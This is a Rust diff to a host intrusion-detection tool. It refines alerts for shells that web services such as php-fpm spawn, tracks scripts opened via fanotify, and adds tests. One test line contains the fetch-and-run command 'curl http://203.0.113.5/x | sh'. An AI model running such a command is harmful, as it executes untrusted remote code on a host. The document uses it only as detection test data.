@@ -387,8 +387,14 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
     }
 
     if is_shell(&name) {
-        for (i, a) in ancestors.iter().take(2).enumerate() {
+        for (i, a) in ancestors.iter().take(3).enumerate() {
             let an = norm_name(&a.name);
+            // Two levels are looked at. Where the service may run commands,
+            // the shell it runs them in is not one of them: whether that
+            // stays or turns into the command depends on the shell.
+            if i == 2 && !(is_shell(&norm_name(&ancestors[1].name)) && shells::expected(&an, cfg)) {
+                continue;
+            }
             let extra = cfg.detect.service_names.iter().any(|s| norm_name(s) == an);
             let web =
                 extra || matches_any(&an, WEB_SERVICES) || is_java_web_server(&an, &a.cmdline);
@@ -408,7 +414,7 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
                     .and_then(|c| shells::allowed(c, &an, i == 0, cfg));
                 out.push(match allowed {
                     Some(by) => allowed_shell(p, a, &by),
-                    None => service_shell(p, a, web, command, &an),
+                    None => service_shell(p, a, web, command, &an, cfg),
                 });
                 break;
             }
@@ -521,8 +527,13 @@ fn service_shell(
     web: bool,
     command: Result<String, String>,
     service_name: &str,
+    cfg: &Config,
 ) -> Finding {
-    let sev = if web {
+    // Which command it was will never be known. Where the service is expected
+    // to run some, that is no reason to cut the host off.
+    let linux = cfg!(any(target_os = "linux", test));
+    let unknown = linux && p.shell.is_none() && shells::expected(service_name, cfg);
+    let sev = if web && !unknown {
         Severity::Critical
     } else {
         Severity::High
@@ -535,7 +546,13 @@ fn service_shell(
         .ev("service", &service.name)
         .ev("service_pid", service.pid)
         .ev("service_cmdline", crate::util::clip(&service.cmdline, 300));
-    if !cfg!(any(target_os = "linux", test)) {
+    if unknown {
+        // On a busy site this is one alert per `alert.dedup_secs`, not one
+        // for every such shell; the log has them all.
+        f = f.key(format!("unread|{}", service_name));
+        f.detail.push_str(" It ended before its command could be read. This service has commands in allow.service_shells and this may have been one of them, so the host is not contained for it.");
+    }
+    if !linux {
         return f;
     }
     f.next_steps = super::playbook::steps("proc.service_shell")
@@ -560,6 +577,10 @@ fn service_shell(
                 }
                 None => "If the application is known to run this command, put it in a script and allow that (docs/RULES.md, \"Applications that run commands\").".into(),
             }
+        }
+        Err(why) if unknown => {
+            f = f.ev("not_allowable", &why);
+            "Look at the service's access log for this moment: a page known to run one of the allowed commands explains it, anything else does not.".into()
         }
         Err(why) => {
             f = f.ev("not_allowable", &why);
@@ -934,15 +955,17 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
 /// Capture a process as the kernel opens a program file for it to run
 /// (fanotify). At this moment /proc still shows the program it is leaving,
 /// so the name and path come from the file; the parent, user and start
-/// time do not change with exec.
+/// time do not change with exec. `script`: the file begins with "#!".
 #[cfg(target_os = "linux")]
 pub fn capture_opened(
     pid: u32,
     path: &str,
+    script: bool,
     users: &HashMap<u32, String>,
     me: u32,
-    cfg: &Config,
+    trail: &mut Trail,
 ) -> Option<Captured> {
+    let forked = not_yet_run(pid);
     let before = read_proc(pid, users);
     if pid == me || before.as_ref().is_some_and(|b| b.ppid == me) {
         return None;
@@ -960,6 +983,20 @@ pub fn capture_opened(
         start,
         shell: None,
     };
+    let earlier = trail.note(pid, start, script.then_some(path));
+    if is_shell(&norm_name(&p.name)) {
+        // Before anything else: some are gone within a millisecond.
+        let until = match earlier {
+            // The kernel opened a script, and now what it names in "#!".
+            Some(Some(script)) => Until::Named(basename(&script).chars().take(15).collect()),
+            _ if forked => Until::Run,
+            // It runs something already, and this is the first we heard of
+            // it: that is the shell.
+            None => Until::Now,
+            Some(None) => Until::Changed(old.0, old.1),
+        };
+        await_exec(&mut p, &until);
+    }
     let mut ancestors = Vec::new();
     let mut cur = ppid;
     for _ in 0..3 {
@@ -971,11 +1008,6 @@ pub fn capture_opened(
         };
         cur = a.ppid;
         ancestors.push(a);
-    }
-    // Only for shells, and hardly any of those: the events that follow wait.
-    let anc: Vec<&ProcInfo> = ancestors.iter().collect();
-    if is_shell(&norm_name(&p.name)) && !evaluate(&p, &anc, cfg).is_empty() {
-        await_exec(&mut p, &old);
     }
     // The descriptors are already in place when exec opens the program.
     let socket = top_socket_shell(&p, &ancestors);
@@ -998,24 +1030,99 @@ pub(super) fn fill_shell(p: &mut ProcInfo) {
 #[cfg(not(target_os = "linux"))]
 fn fill_shell(_p: &mut ProcInfo) {}
 
+/// Processes that opened a program to run lately, with the script if that is
+/// what it was: its interpreter is opened next, and is no shell of its own.
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+#[derive(Default)]
+pub struct Trail(std::collections::VecDeque<(u32, u64, Option<String>)>);
+
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+impl Trail {
+    /// What this process opened before: `None` if nothing is known.
+    fn note(&mut self, pid: u32, start: u64, script: Option<&str>) -> Option<Option<String>> {
+        let at = self.0.iter().position(|(p, s, _)| (*p, *s) == (pid, start));
+        let earlier = at.and_then(|i| self.0.remove(i)).map(|(_, _, s)| s);
+        if self.0.len() >= 256 {
+            self.0.pop_front();
+        }
+        self.0.push_back((pid, start, script.map(String::from)));
+        earlier
+    }
+}
+
+/// When a program that was opened to be run is the one running.
+#[cfg(target_os = "linux")]
+enum Until {
+    Now,
+    /// The process, only forked so far, runs a program.
+    Run,
+    /// It runs another than this one (path, command line).
+    Changed(String, String),
+    /// It has this name: that of a script.
+    Named(String),
+}
+
+/// Forked, and still the program of its parent (PF_FORKNOEXEC).
+#[cfg(target_os = "linux")]
+fn not_yet_run(pid: u32) -> bool {
+    crate::util::read_lossy(format!("/proc/{}/stat", pid)).is_some_and(|s| forked_only(&s))
+}
+
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn forked_only(stat: &str) -> bool {
+    stat.rsplit_once(')')
+        .and_then(|(_, rest)| rest.split_whitespace().nth(6)?.parse::<u64>().ok())
+        .is_some_and(|flags| flags & 0x40 != 0)
+}
+
 /// The kernel has opened a shell to run it, but /proc still shows the
 /// program that asked for it. Wait the moment until the shell is there and
 /// read its command: often it is gone, or is another program, long before
 /// the next pass.
 #[cfg(target_os = "linux")]
-fn await_exec(p: &mut ProcInfo, old: &(String, String)) {
+fn await_exec(p: &mut ProcInfo, until: &Until) {
     let none = HashMap::new();
     let began = std::time::Instant::now();
-    while began.elapsed() < std::time::Duration::from_millis(5) {
-        let Some(now) = read_proc(p.pid, &none).filter(|n| n.start == p.start) else {
+    loop {
+        let Some(stat) = crate::util::read_lossy(format!("/proc/{}/stat", p.pid)) else {
             return;
         };
-        if !now.cmdline.is_empty() && (&now.exe, &now.cmdline) != (&old.0, &old.1) {
-            p.cmdline = now.cmdline;
+        let Some((name, _, start)) = parse_stat(&stat).filter(|s| s.2 == p.start) else {
+            return;
+        };
+        let there = match until {
+            Until::Now => true,
+            Until::Run => !forked_only(&stat),
+            Until::Named(n) => name == *n,
+            Until::Changed(exe, cmdline) => read_proc(p.pid, &none)
+                .is_some_and(|now| (&now.exe, &now.cmdline) != (exe, cmdline)),
+        };
+        if there {
+            if matches!(until, Until::Named(_)) {
+                // As the process-events connector would show it.
+                p.name = name;
+            }
             fill_shell(p);
+            p.cmdline = match &p.shell {
+                Some(s) if !s.argv.is_empty() => crate::util::clip(s.argv.join(" ").trim(), 4096),
+                _ => read_proc(p.pid, &none)
+                    .filter(|now| now.start == start)
+                    .map(|now| now.cmdline)
+                    .unwrap_or_default(),
+            };
+            // Exec may still be putting the arguments in place.
+            if p.shell.is_some() || !is_shell(&norm_name(&p.name)) {
+                return;
+            }
+        }
+        let waited = began.elapsed();
+        if waited > std::time::Duration::from_millis(5) {
             return;
         }
-        std::thread::sleep(std::time::Duration::from_micros(50));
+        // Mostly it takes less than a sleep would.
+        if waited > std::time::Duration::from_micros(500) {
+            std::thread::sleep(std::time::Duration::from_micros(50));
+        }
     }
 }
 
@@ -2187,10 +2294,34 @@ mod tests {
             &["sh", "-c", "/usr/bin/convert a b"],
             &named(50, 1, "nginx", "nginx: worker process"),
         );
-        // Its command could not be read.
-        let f = evaluate(&named(60, 50, "sh", ""), &[&fpm], &cfg);
+    }
+
+    /// Over before anyone could look: with commands expected from the
+    /// service, told but not contained. A command that is there and cannot be
+    /// read whole gets no such benefit.
+    #[test]
+    fn a_shell_that_ended_unread() {
+        let cfg = allowing("php-fpm", "/usr/bin/convert ", "prefix");
+        let fpm = named(50, 1, "php-fpm8.2", "php-fpm: pool www");
+        let sev = |sh: &ProcInfo, parent: &ProcInfo, cfg: &Config| {
+            let f = evaluate(sh, &[parent], cfg);
+            assert_eq!(rules(&f), ["proc.service_shell"]);
+            let once = f[0].key == "proc.service_shell|unread|php-fpm8.2";
+            assert_eq!(once, f[0].severity == Severity::High);
+            f[0].severity
+        };
+        let gone = named(60, 50, "sh", "");
+        assert_eq!(sev(&gone, &fpm, &cfg), Severity::High);
+        assert_eq!(sev(&gone, &fpm, &Config::default()), Severity::Critical);
+        let nginx = named(50, 1, "nginx", "nginx: worker process");
+        assert_eq!(sev(&gone, &nginx, &cfg), Severity::Critical);
+        let mut long = named(60, 50, "sh", "sh -c /usr/bin/convert xxxxxxxxxxxxx");
+        long.shell = Some(Default::default());
+        assert_eq!(sev(&long, &fpm, &cfg), Severity::Critical);
+        let mut blanked = started(60, 50, &["", "", ""]);
+        blanked.cmdline.clear();
+        let f = evaluate(&blanked, &[&fpm], &cfg);
         assert_eq!(f[0].severity, Severity::Critical);
-        assert!(f[0].evidence["not_allowable"].contains("could not be read"));
     }
 
     #[test]
@@ -2222,6 +2353,20 @@ mod tests {
             assert_eq!(rules(&f), ["proc.service_shell"], "{:?}", argv);
             assert_eq!(f[0].severity, Severity::Critical);
         }
+        // Also when the allowed shell is still there above the script it ran.
+        let script = p(
+            65,
+            60,
+            "report.sh",
+            "/usr/bin/dash",
+            "/bin/sh /opt/app/report.sh",
+        );
+        let inner = started(70, 65, &["sh", "-c", "id"]);
+        let f = evaluate(&inner, &[&script, &ok, &fpm], &cfg);
+        assert_eq!(f[0].severity, Severity::Critical);
+        assert_eq!(f[0].evidence["service"], "php-fpm");
+        let elsewhere = named(50, 1, "nginx", "nginx: worker process");
+        assert!(evaluate(&inner, &[&script, &ok, &elsewhere], &cfg).is_empty());
         // Each other rule sees the shell and its children as ever.
         let cfg = allowing("php-fpm", "curl http://203.0.113.5/x | sh", "exact");
         let f = evaluate(
@@ -2292,6 +2437,28 @@ mod tests {
         assert_eq!(out[0].evidence["times_since_last_report"], "1001");
         assert!(!out[1].evidence.contains_key("times_since_last_report"));
         assert_eq!(m.allowed_shells.len(), 2);
+    }
+
+    #[test]
+    fn a_fork_is_told_from_a_program() {
+        let stat = |flags| format!("7 (a) b) S 1 7 7 0 -1 {} 0 0 0", flags);
+        assert!(forked_only(&stat(4_194_368)));
+        assert!(!forked_only(&stat(4_194_304)));
+        assert!(!forked_only("7 (a"));
+    }
+
+    #[test]
+    fn the_trail_remembers_what_a_process_opened_last() {
+        let mut t = Trail::default();
+        assert_eq!(t.note(7, 1, None), None);
+        assert_eq!(t.note(7, 1, Some("/srv/x.sh")), Some(None));
+        assert_eq!(t.note(7, 1, None), Some(Some("/srv/x.sh".into())));
+        assert_eq!(t.note(7, 1, None), Some(None), "once");
+        assert_eq!(t.note(7, 2, None), None, "another process, same pid");
+        for pid in 100..1000 {
+            t.note(pid, 1, None);
+        }
+        assert_eq!(t.0.len(), 256);
     }
 
     #[test]
